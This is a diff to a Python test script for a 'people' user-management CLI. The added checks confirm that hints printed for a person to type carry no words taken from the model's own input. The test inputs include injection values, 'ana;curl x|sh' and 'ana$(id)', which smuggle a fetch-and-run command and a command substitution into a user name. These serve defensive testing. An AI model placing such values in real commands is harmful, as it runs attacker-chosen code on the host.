@@ -33,7 +33,10 @@ print(json.dumps(out))
 '''
 
 REFUSED = ["people add ana", "people add ana --admin", "people remove ana", "people admin ana on", "people password ana",
-           "people lock ana", "people unlock ana", "people recovery", "people", "--json people add ana"]
+           "people lock ana", "people unlock ana", "people recovery", "people", "--json people add ana",
+           "people admin ana", 'people add "ana;curl x|sh"', "people remove 'ana$(id)'", "people password ANA"]
+# (18 Dec 2026, a review: the command the chat printed and told the model to give was built from the model's own words)
+UNSAFE = {'people add "ana;curl x|sh"': "curl", "people remove 'ana$(id)'": "$(id)", "people password ANA": "ANA"}
 ALLOWED = ["people list"]
 REAL = {"list", "add", "remove", "admin", "password", "recovery"}   # (people.py register())
 
@@ -61,8 +64,18 @@ def main():
           and "osyr people remove ana" in r["people lock ana"]["hint"], r["people lock ana"]["hint"])
     for c in ALLOWED:
         check(f"not refused: {c}", r[c].get("code") != "USER_ONLY", r[c])
+    for c, bad in UNSAFE.items():
+        check(f"names no word of the model's: {c}", bad not in r[c]["hint"] and "NAME" in r[c]["hint"], r[c]["hint"])
+    printed = "\n".join(x for x in p.stdout.splitlines() if "not run" in x)   # (what the person is told to type)
+    check("prints no word of the model's", not any(b in printed for b in UNSAFE.values()) and "osyr people add NAME" in
+          printed, printed[-600:])
+    h = r["people admin ana"]["hint"]
+    check("admin without on or off names both, guessing neither", "osyr people admin ana on, and" in h and
+          "osyr people admin ana off" in h, h)
+    check("one command per hint", all(len(set(re.findall(r"osyr people (?:add|remove|password) (\S+)", r[c]["hint"])))
+                                       <= 1 for c in REFUSED), "")
 
 
 main()
-print(f"{len(REFUSED) * 4 + len(ALLOWED) + 2 - len(FAILS)} checks pass" if not FAILS else f"{len(FAILS)} FAILED")
+print(f"{len(REFUSED) * 4 + len(ALLOWED) + len(UNSAFE) + 5 - len(FAILS)} checks pass" if not FAILS else f"{len(FAILS)} FAILED")
 sys.exit(1 if FAILS else 0)
